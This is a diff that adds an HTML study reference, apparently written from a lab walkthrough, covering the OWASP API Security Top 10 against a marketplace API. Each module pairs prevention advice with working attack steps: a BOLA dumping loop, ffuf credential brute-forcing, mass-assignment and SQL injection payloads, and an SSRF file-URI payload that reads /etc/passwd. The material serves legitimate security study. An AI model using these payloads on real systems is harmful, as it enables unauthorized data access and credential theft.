@@ -1,0 +1,218 @@
+<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>API Attacks</title><style>
+:root{--bg:#0a0e14;--panel:#111722;--panel2:#141b26;--border:#22303f;--green:#9fef00;--green-dim:#5c7a17;--white:#e6edf3;--grey:#8b95a1;--red:#ff5c5c;--orange:#ffb454;--blue:#58a6ff;}
+*{box-sizing:border-box;}body{background:var(--bg);color:var(--white);margin:0;padding:0;font-family:'Segoe UI',Arial,sans-serif;line-height:1.65;}
+.page{max-width:960px;margin:0 auto;padding:40px 28px 80px;}
+h1,h2,h3{font-family:'Consolas','Menlo',monospace;color:var(--white);}
+code{font-family:'Consolas','Menlo',monospace;background:#1a2230;color:var(--green);padding:1px 5px;border-radius:3px;font-size:.91em;}
+.cover{text-align:center;padding:80px 20px 50px;border-bottom:2px solid var(--green);margin-bottom:10px;}
+.cover-badge{display:inline-block;color:var(--bg);background:var(--green);font-family:'Consolas',monospace;font-weight:bold;padding:6px 16px;border-radius:3px;letter-spacing:2px;font-size:13px;}
+.cover-title{font-size:32px;margin:22px 0 12px;}.cover-sub{color:var(--grey);font-size:15px;margin-bottom:30px;}
+.cover-meta div{border-left:3px solid var(--green-dim);padding:5px 13px;font-size:13.5px;max-width:620px;margin:10px auto;}
+.toc{padding:28px 0 8px;}.toc h2{color:var(--green);font-size:13px;letter-spacing:3px;text-transform:uppercase;border-bottom:1px solid var(--border);padding-bottom:9px;}
+.toc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:13px;}
+.toc-item{display:flex;align-items:center;gap:10px;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:10px 13px;text-decoration:none;color:var(--white);font-size:13.5px;}
+.toc-num{color:var(--green);font-family:'Consolas',monospace;font-weight:bold;font-size:12px;}
+.module{padding:36px 0;border-top:1px solid var(--border);}
+.module h2{font-size:20px;display:flex;align-items:center;gap:12px;margin-bottom:14px;}
+.tag{background:var(--green);color:var(--bg);font-size:12px;padding:3px 9px;border-radius:4px;font-weight:bold;}
+.module h3{color:var(--green);font-size:15px;margin-top:22px;border-left:3px solid var(--green);padding-left:9px;}
+p{color:#c8d1dc;font-size:15px;}
+pre.code{background:#0d1117;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:6px;padding:11px 14px;overflow-x:auto;white-space:pre-wrap;word-wrap:break-word;margin:9px 0;}
+pre.code code{background:none;padding:0;color:var(--white);font-size:13px;}
+pre.code .usr{color:var(--green);} pre.code .path{color:var(--blue);} pre.code .dollar{color:var(--grey);}
+.code-label{color:var(--blue);font-size:10px;letter-spacing:1px;text-transform:uppercase;margin:11px 0 -4px 0;font-family:'Consolas',monospace;}
+pre.output{background:#0a0e14;border:1px solid var(--border);border-radius:6px;padding:11px 14px;white-space:pre-wrap;word-wrap:break-word;margin:5px 0 12px;color:#9fb0c3;font-size:12.5px;}
+.opts{width:100%;border-collapse:collapse;margin:9px 0 15px;font-size:13px;}
+.opts th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.opts td{padding:8px 9px;border-bottom:1px solid #1a2230;color:#c8d1dc;vertical-align:top;}
+.opts td.flag{font-family:'Consolas',monospace;color:var(--green);white-space:nowrap;font-weight:bold;}
+.cheat{width:100%;border-collapse:collapse;margin:12px 0;font-size:12px;}
+.cheat th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.cheat td{padding:6px 9px;border-bottom:1px solid #1a2230;vertical-align:top;}
+.callout{display:flex;gap:10px;background:var(--panel2);border-radius:6px;padding:10px 14px;margin:12px 0;font-size:13.5px;color:#c8d1dc;border-left:3px solid var(--grey);}
+.callout.tip{border-left-color:var(--green);} .callout.warn{border-left-color:var(--orange);} .callout.note{border-left-color:var(--blue);}
+.diagram{margin:14px 0;border-radius:10px;overflow:hidden;box-shadow:0 0 0 1px var(--border);}
+.diagram svg{display:block;width:100%;height:auto;}
+footer{text-align:center;padding:28px 20px;color:var(--grey);font-size:12px;border-top:1px solid var(--border);font-family:'Consolas',monospace;}
+@media print{body{background:#0a0e14!important;-webkit-print-color-adjust:exact;print-color-adjust:exact;}}
+@media (max-width:700px){.toc-grid{grid-template-columns:1fr;}}
+</style>
+<body><div class='page'><section class="cover">
+<div class="cover-badge">WEB &middot; API SECURITY</div>
+<h1 class="cover-title">API ATTACKS</h1>
+<p class="cover-sub">OWASP API Security Top 10 (2023) &middot; BOLA &middot; BFLA &middot; SSRF &middot; Mass Assignment</p>
+<div class="cover-meta">
+<div><span>Focus</span>Exploiting all 10 OWASP API Security risks against a RESTful e-commerce marketplace API</div>
+</div></section><section class="toc"><h2>Contents</h2><div class="toc-grid">
+<a class="toc-item" href="#s01"><span class="toc-num">01</span><span>Introduction &amp; OWASP API Top 10</span></a>
+<a class="toc-item" href="#s02"><span class="toc-num">02</span><span>Broken Object Level Authorization</span></a>
+<a class="toc-item" href="#s03"><span class="toc-num">03</span><span>Broken Authentication</span></a>
+<a class="toc-item" href="#s04"><span class="toc-num">04</span><span>Broken Object Property Level Auth</span></a>
+<a class="toc-item" href="#s05"><span class="toc-num">05</span><span>Unrestricted Resource Consumption</span></a>
+<a class="toc-item" href="#s06"><span class="toc-num">06</span><span>Broken Function Level Authorization</span></a>
+<a class="toc-item" href="#s07"><span class="toc-num">07</span><span>Sensitive Business Flows</span></a>
+<a class="toc-item" href="#s08"><span class="toc-num">08</span><span>Server-Side Request Forgery</span></a>
+<a class="toc-item" href="#s09"><span class="toc-num">09</span><span>Security Misconfiguration</span></a>
+<a class="toc-item" href="#s10"><span class="toc-num">10</span><span>Improper Inventory Management</span></a>
+<a class="toc-item" href="#s11"><span class="toc-num">11</span><span>Unsafe Consumption of APIs</span></a>
+<a class="toc-item" href="#s12"><span class="toc-num">12</span><span>Cheat Sheet</span></a>
+</div></section><section class="module" id="s01"><h2><span class="tag">01</span> Introduction &amp; OWASP API Top 10</h2>
+<p>Web APIs (REST, SOAP, GraphQL, gRPC) are the backbone of modern software integration. Because they move data between diverse systems, they carry a broad and distinct attack surface, standardized by OWASP into the API Security Top 10.</p>
+<table class='opts'><thead><tr><th>Risk</th><th>Description</th></tr></thead><tbody>
+<tr><td class='flag'>API1 -- BOLA</td><td>Authenticated users can access data/objects they don't own</td></tr>
+<tr><td class='flag'>API2 -- Broken Authentication</td><td>Auth mechanisms can be bypassed or brute-forced</td></tr>
+<tr><td class='flag'>API3 -- Broken Object Property Auth</td><td>Sensitive fields are exposed or mass-assignable</td></tr>
+<tr><td class='flag'>API4 -- Unrestricted Resource Consumption</td><td>No limits on requests consuming bandwidth/CPU/storage</td></tr>
+<tr><td class='flag'>API5 -- BFLA</td><td>Unauthorized users can invoke privileged endpoints</td></tr>
+<tr><td class='flag'>API6 -- Sensitive Business Flows</td><td>Business logic can be abused for financial gain</td></tr>
+<tr><td class='flag'>API7 -- SSRF</td><td>Unvalidated URLs/URIs let the API fetch internal resources</td></tr>
+<tr><td class='flag'>API8 -- Security Misconfiguration</td><td>Injection flaws, weak headers, and other misconfigs</td></tr>
+<tr><td class='flag'>API9 -- Improper Inventory Mgmt</td><td>Old/undocumented API versions remain reachable</td></tr>
+<tr><td class='flag'>API10 -- Unsafe API Consumption</td><td>Blind trust in data/behavior of third-party APIs</td></tr>
+</tbody></table>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>Role naming convention seen in this module: roles share the name of the endpoint they unlock, e.g. role <code>Suppliers_GetAll</code> grants <code>GET /api/v1/suppliers</code>. Always check <code>/api/v1/roles/current-user</code> first.</div></div>
+</section><section class="module" id="s02"><h2><span class="tag">02</span> Broken Object Level Authorization (BOLA)</h2>
+<p><b>CWE-639.</b> An endpoint is vulnerable if it fails to verify the authenticated user actually owns/may view the object referenced by an ID/GUID parameter -- aka IDOR.</p>
+<div class="code-label">Baseline -- fetch own company via current-user context</div>
+<pre class="code"><code>GET /api/v1/supplier-companies/current-user
+Authorization: Bearer &lt;JWT&gt;</code></pre>
+<div class="code-label">Vulnerable endpoint takes a plain integer ID instead of trusting the JWT</div>
+<pre class="code"><code>GET /api/v1/supplier-companies/yearly-reports/1</code></pre>
+<div class="code-label">Mass-abuse with a loop -- dump every report regardless of ownership</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> for ((i=1; i&lt;=20; i++)); do
+curl -s -w "\n" -X GET "http://TARGET/api/v1/supplier-companies/yearly-reports/$i" \
+  -H 'accept: application/json' \
+  -H "Authorization: Bearer $JWT" | jq
+done</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>A numeric/sequential ID in place of a GUID is a strong BOLA signal -- it is trivially enumerable with a for-loop or ffuf <code>FUZZ</code>.</div></div>
+<h3>Prevention</h3>
+<p>Compare the object's owning-entity ID (e.g. <code>companyID</code>) against the authenticated user's own ID server-side on every request; deny on mismatch.</p>
+</section><section class="module" id="s03"><h2><span class="tag">03</span> Broken Authentication</h2>
+<p><b>CWE-307.</b> Authentication is broken if its mechanisms can be bypassed or brute-forced due to missing rate-limiting or a weak password policy.</p>
+<div class="code-label">Weak policy disclosed via a validation error</div>
+<pre class="output">400 - "Password must be at least 6 characters long"</pre>
+<div class="code-label">Confirm the policy accepts weak secrets (e.g. all-digits, 6 chars)</div>
+<pre class="code"><code>PATCH /api/v1/customers/current-user
+{ "password": "123456", ... }   -&gt; success: true</code></pre>
+<div class="code-label">Get the sign-in failure string, then brute-force email+password together with ffuf</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> ffuf -w passwords.txt:PASS -w customerEmails.txt:EMAIL \
+  -u http://TARGET/api/v1/authentication/customers/sign-in -X POST \
+  -H "Content-Type: application/json" \
+  -d '{"Email": "EMAIL", "Password": "PASS"}' \
+  -fr "Invalid Credentials" -t 100</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Target a short list of high-value emails rather than the whole user base to keep the fuzz (email &times; password) search space manageable.</div></div>
+<p>Also brute-forceable when present: OTPs and security-question answers, if they have low entropy and no rate-limit.</p>
+<h3>Prevention</h3>
+<table class='opts'><thead><tr><th>Control</th><th>Detail</th></tr></thead><tbody>
+<tr><td class='flag'>Rate-limit sign-in</td><td>Cap attempts per IP/account within a time window</td></tr>
+<tr><td class='flag'>Strong password policy</td><td>12+ chars, complexity, breach-list check, history, expiry</td></tr>
+<tr><td class='flag'>MFA</td><td>Require an OTP step before full authentication</td></tr>
+</tbody></table>
+</section><section class="module" id="s04"><h2><span class="tag">04</span> Broken Object Property Level Authorization</h2>
+<p>Two subclasses: <b>Excessive Data Exposure</b> (API3 / CWE-213) returns fields the caller shouldn't see; <b>Mass Assignment</b> (CWE-915) lets the caller write fields it shouldn't control.</p>
+<h3>Excessive Data Exposure</h3>
+<div class="code-label">Customer-facing endpoint leaks supplier PII</div>
+<pre class="code"><code>GET /api/v1/suppliers
+-&gt; returns id, companyID, name, <b>email</b>, <b>phoneNumber</b></code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Business impact: customers can contact suppliers directly, bypassing the marketplace fee entirely.</div></div>
+<h3>Mass Assignment</h3>
+<div class="code-label">PATCH accepts a field the caller should never control</div>
+<pre class="code"><code>PATCH /api/v1/supplier-companies
+{ "id": "...", "isExemptedFromMarketplaceFee": 1 }</code></pre>
+<pre class="output">-&gt; success: true; current-user now shows isExemptedFromMarketplaceFee: 1</pre>
+<h3>Prevention</h3>
+<p>Never serialize the domain model directly -- use dedicated request/response DTOs that whitelist exactly the fields a given role may read or write.</p>
+</section><section class="module" id="s05"><h2><span class="tag">05</span> Unrestricted Resource Consumption</h2>
+<p><b>CWE-400.</b> Missing limits on file size, type, or request rate let a single user exhaust disk, bandwidth, or CPU.</p>
+<div class="code-label">Generate an oversized "PDF" and upload it -- no size check</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> dd if=/dev/urandom of=cert.pdf bs=1M count=30
+POST /api/v1/supplier-companies/certificates-of-incorporation
+-&gt; success: true, fileSize: 31457280</code></pre>
+<div class="code-label">Swap extension to .exe -- no content/type validation either</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> dd if=/dev/urandom of=reverse-shell.exe bs=1M count=10
+POST /api/v1/supplier-companies/certificates-of-incorporation
+-&gt; success: true  (accepted despite .exe)</code></pre>
+<div class="code-label">ASP.NET Core serves wwwroot/ publicly by default -- fetch the uploaded file back</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> curl -O http://TARGET/SupplierCompaniesCertificatesOfIncorporations/reverse-shell.exe</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>No size/type limit + repeated upload = disk-exhaustion DoS. No extension filtering = arbitrary file planting (malware hosting / social-engineering payloads) under a trusted domain.</div></div>
+<h3>Prevention</h3>
+<p>Enforce max file size, allowlist extensions/content-type, scan uploads with AV (e.g. ClamAV), and require authN/authZ before any file is written to or served from a public directory like <code>wwwroot</code>.</p>
+</section><section class="module" id="s06"><h2><span class="tag">06</span> Broken Function Level Authorization (BFLA)</h2>
+<p><b>CWE-200.</b> Unlike BOLA (authorized user, wrong object), BFLA is an <i>unauthorized</i> user reaching a privileged endpoint entirely because the role check was never implemented.</p>
+<div class="code-label">User has zero roles assigned</div>
+<pre class="output">GET /api/v1/roles/current-user -&gt; "User does not have any roles assigned"</pre>
+<div class="code-label">Yet the role-gated endpoint still responds</div>
+<pre class="code"><code>GET /api/v1/products/discounts   (requires ProductDiscounts_GetAll)
+-&gt; 200 OK, full discount list returned anyway</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Always try a sensitive-looking endpoint even when <code>roles/current-user</code> comes back empty -- missing server-side checks are common.</div></div>
+<h3>Prevention</h3>
+<p>Enforce the role/claim check at the source-code level on every endpoint, independent of what the client believes it's allowed to call.</p>
+</section><section class="module" id="s07"><h2><span class="tag">07</span> Unrestricted Access to Sensitive Business Flows</h2>
+<p>Exposing or failing to rate-limit a business-critical flow lets users undermine the business model itself, even without a classic "bug".</p>
+<div class="code-label">Leaked discount schedule (from the BFLA above) tells you exactly when/what to buy</div>
+<pre class="output">productID: a923b706-...  rate: 70%  start: 2023-03-15  end: 2023-09-15</pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Combine with Unrestricted Resource Consumption on the purchase endpoint: buy out all stock the instant a discount starts, resell later at full price.</div></div>
+<h3>Prevention</h3>
+<p>Treat endpoints that reveal pricing/discount/inventory timing as sensitive business data -- gate them behind strict, role-based access control.</p>
+</section><section class="module" id="s08"><h2><span class="tag">08</span> Server-Side Request Forgery (SSRF)</h2>
+<p><b>CWE-918</b> (aka Cross-Site Port Attack). If the API fetches a resource from a user-controlled URI without validation, an attacker can redirect that fetch to internal/local resources.</p>
+<div class="code-label">Upload flow stores a legitimate file URI</div>
+<pre class="code"><code>POST /api/v1/supplier-companies/certificates-of-incorporation
+-&gt; fileURI: "wwwroot/SupplierCompaniesCertificatesOfIncorporations/cert.pdf"</code></pre>
+<div class="code-label">PATCH lets you overwrite that URI directly -- point it at a local file</div>
+<pre class="code"><code>PATCH /api/v1/supplier-companies
+{ "certificateOfIncorporationPDFFileURI": "/etc/passwd" }</code></pre>
+<div class="code-label">The "get certificate" endpoint happily reads and base64-returns it</div>
+<pre class="code"><code>GET /api/v1/supplier-companies/{ID}/certificates-of-incorporation
+-&gt; { "base64Data": "cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaA==..." }</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Decode with CyberChef's "From Base64" recipe -- confirms local file read (<code>/etc/passwd</code>, then try <code>/etc/shadow</code>).</div></div>
+<h3>Prevention</h3>
+<p>Never let a user-controlled value become a server-side file/URL path. Restrict uploads and their URIs to a single whitelisted directory, and serve "get file" endpoints exclusively from that directory, regardless of what the stored URI says.</p>
+</section><section class="module" id="s09"><h2><span class="tag">09</span> Security Misconfiguration</h2>
+<p><b>CWE-89.</b> APIs inherit the same misconfiguration classes as traditional web apps -- most notably injection, due to unsafe query construction.</p>
+<div class="code-label">Baseline count query</div>
+<pre class="code"><code>GET /api/v1/products/laptop/count  -&gt; productsCount: 18</code></pre>
+<div class="code-label">Single quote breaks the query -- SQLi confirmed</div>
+<pre class="output">GET /api/v1/products/laptop'/count -&gt; errorMessage: "An error has occurred!"</pre>
+<div class="code-label">Classic OR 1=1 boolean bypass -- dumps the true table count</div>
+<pre class="code"><code>GET /api/v1/products/laptop' OR 1=1 --/count  -&gt; productsCount: 720</code></pre>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>Also check HTTP response headers -- a missing/overly-permissive <code>Access-Control-Allow-Origin</code> (CORS) is a security misconfiguration that can enable CSRF.</div></div>
+<h3>Prevention</h3>
+<p>Use parameterized queries / an ORM for all user-controlled input in SQL; never concatenate raw strings. Apply OWASP Secure Headers guidance for HTTP response headers.</p>
+</section><section class="module" id="s10"><h2><span class="tag">10</span> Improper Inventory Management</h2>
+<p>Outdated or undocumented API versions left reachable expand the attack surface and often skip security controls added later.</p>
+<div class="code-label">An older, "legacy/deleted data" version is still live and unauthenticated</div>
+<pre class="code"><code>GET /api/v0/customers/deleted
+-&gt; 200 OK -- no lock icon, no JWT required</code></pre>
+<pre class="output">{ id, name, email, phoneNumber, birthDate, <b>passwordHash</b> }  (multiple deleted customers)</pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Combines with Excessive Data Exposure: leaked password hashes enable offline cracking, and password reuse may compromise still-active accounts.</div></div>
+<h3>Prevention</h3>
+<p>Remove deprecated versions entirely, or at minimum restrict them to internal/dev use with strict authentication -- never leave an old version reachable by anonymous external users.</p>
+</section><section class="module" id="s11"><h2><span class="tag">11</span> Unsafe Consumption of APIs</h2>
+<p><b>CWE-1357</b> (Reliance on Insufficiently Trustworthy Component). Risk shifts from your own API to how it trusts and consumes <i>other</i> APIs.</p>
+<table class='opts'><thead><tr><th>Risk</th><th>Detail</th></tr></thead><tbody>
+<tr><td class='flag'>Insecure transmission</td><td>Unencrypted channel exposes data to interception</td></tr>
+<tr><td class='flag'>Inadequate validation</td><td>Trusting third-party data blindly enables injection/RCE downstream</td></tr>
+<tr><td class='flag'>Weak authentication</td><td>Poor auth to the upstream API risks unauthorized access</td></tr>
+<tr><td class='flag'>Insufficient rate-limiting</td><td>One side can overwhelm the other -&gt; DoS</td></tr>
+<tr><td class='flag'>Inadequate monitoring</td><td>API-to-API incidents go undetected</td></tr>
+</tbody></table>
+<h3>Prevention</h3>
+<p>Encrypt all transit, validate/sanitize every field received from a third-party API before use, authenticate robustly in both directions, rate-limit, and monitor API-to-API traffic like any other trust boundary.</p>
+</section><section class="module" id="s12"><h2><span class="tag">12</span> Cheat Sheet</h2>
+<table class='cheat'><thead><tr><th>Risk</th><th>Quick test</th></tr></thead><tbody>
+<tr><td>Recon</td><td><code>/api/v1/roles/current-user</code> -- always check assigned roles first</td></tr>
+<tr><td>BOLA</td><td>Swap a sequential/GUID ID param; loop <code>for ((i=1;i&lt;=N;i++))</code> to mass-dump</td></tr>
+<tr><td>Broken Auth</td><td>Weak password policy error leak -&gt; ffuf EMAIL+PASS against sign-in with <code>-fr "Invalid Credentials"</code></td></tr>
+<tr><td>Excessive Data Exposure</td><td>Diff returned fields vs. what the caller's role should see (email, phone, hashes)</td></tr>
+<tr><td>Mass Assignment</td><td>PATCH/POST a field you weren't given a form control for (e.g. <code>isExempted...: 1</code>)</td></tr>
+<tr><td>Resource Consumption</td><td><code>dd if=/dev/urandom of=x.pdf bs=1M count=30</code>; also retry with <code>.exe</code> extension</td></tr>
+<tr><td>Static file disclosure</td><td><code>curl -O http://TARGET/&lt;uploadDir&gt;/&lt;filename&gt;</code> (ASP.NET wwwroot is public by default)</td></tr>
+<tr><td>BFLA</td><td>Call a role-gated endpoint anyway, even with zero/mismatched roles</td></tr>
+<tr><td>Sensitive business flow</td><td>Look for pricing/discount/inventory timing data with no access control</td></tr>
+<tr><td>SSRF via file URI</td><td>PATCH the stored file-URI field to <code>/etc/passwd</code>, then GET it back as base64</td></tr>
+<tr><td>SQLi</td><td><code>laptop' OR 1=1 --</code> against a string-concatenated query param</td></tr>
+<tr><td>Old API versions</td><td>Check Swagger's version dropdown (e.g. <code>/api/v0/...</code>) for unauthenticated legacy endpoints</td></tr>
+<tr><td>Unsafe API consumption</td><td>Audit how your API trusts/validates data it receives from other APIs</td></tr>
+</tbody></table>
+</section><footer>API Attacks &middot; OWASP API Security Top 10 (2023) &middot; Personal study reference</footer></div></body></html>
